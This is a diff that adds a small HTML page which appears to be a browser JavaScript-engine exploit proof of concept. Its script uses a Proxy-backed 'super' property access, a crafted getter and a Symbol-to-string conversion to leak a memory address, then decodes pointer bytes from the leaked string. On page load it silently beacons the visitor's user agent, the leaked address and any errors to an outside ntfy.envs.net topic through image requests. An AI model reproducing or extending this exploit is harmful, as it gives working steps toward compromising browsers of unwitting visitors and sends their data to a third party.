@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>l</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:13px/1.45 monospace;padding:10px}
+  #big{font:17px/1.4 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #log{color:#9a85b8;font-size:11px;white-space:pre-wrap;margin-top:10px}
+</style>
+</head>
+<body>
+<div id="big">l starting…</div>
+<div id="log"></div>
+<script>
+// Addrof on its own: no buffers, no graph. The leaked string's length is the
+// one allocation that can be tens of megabytes, and this measures it.
+window.addEventListener("error", function (e) {
+  try {
+    var t = "LERR " + (e.message || "?") + " @" + (e.lineno || 0);
+    var i = new Image();
+    i.src = "https://ntfy.envs.net/rmiharg-949beb0e10cc4fa0b3/publish?message=" + encodeURIComponent(t);
+  } catch (x) {}
+});
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var seq = 0;
+  function send(line) {
+    seq++;
+    var t = "L " + seq + " " + line;
+    try { var img = new Image(); img.src = "https://ntfy.envs.net/" + TOPIC + "/publish?message=" + encodeURIComponent(t); } catch (e) {}
+    try { console.log("[L] " + t); } catch (e) {}
+    logEl.textContent += t + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  send("START ua=" + navigator.userAgent.slice(0, 70));
+  show("l: leaking…");
+
+  var probe = { mark: 0x1337 };
+  var out = null, len = -1;
+
+  try {
+    class Leaker { leak() { return super.foo; } }
+    Leaker.prototype.__proto__ = new Proxy({}, { get: function (t, p, r) { return r; } });
+    var leakFn = Leaker.prototype.leak;
+    var scope = (function () { return leakFn(); })();
+
+    var getter = function () {};
+    for (var i = 0; i < 0x2000; i++) getter[i] = i;
+    getter[0] = probe;
+
+    Object.defineProperty(scope, "a", { get: getter, configurable: true });
+    var sym = Object(scope.a);
+
+    var s = sym.toString();
+    len = s.length;
+    send("STRING len=" + len + " mb=" + (len / 1048576).toFixed(2));
+
+    // read the pointer words without copying the string
+    var view = new DataView(new ArrayBuffer(8));
+    var addr = null;
+    if (len >= 11) {
+      for (var q = 0; q < 4; q++) {
+        var c = s.charCodeAt(7 + q);
+        view.setUint8(q * 2, c & 0xff);
+        view.setUint8(q * 2 + 1, c >> 8);
+      }
+      addr = { lo: view.getUint32(0, true), hi: view.getUint32(4, true) };
+      out = (addr.hi >>> 0).toString(16).padStart(8, "0") + (addr.lo >>> 0).toString(16).padStart(8, "0");
+      send("ADDR 0x" + out + " plausible=" + (addr.hi >= 1 && addr.hi <= 0xffff && addr.lo > 0x1000));
+    }
+  } catch (e) {
+    send("LEAK threw=" + e.name + ":" + String(e.message).slice(0, 40));
+    show("l\nleak threw: " + e.name);
+    return;
+  }
+
+  show("l\nstring len=" + len + " (" + (len / 1048576).toFixed(2) + " MB)\naddr=0x" + out);
+  send("VERDICT len=" + len);
+  send("DONE");
+})();
+</script>
+</body>
+</html>
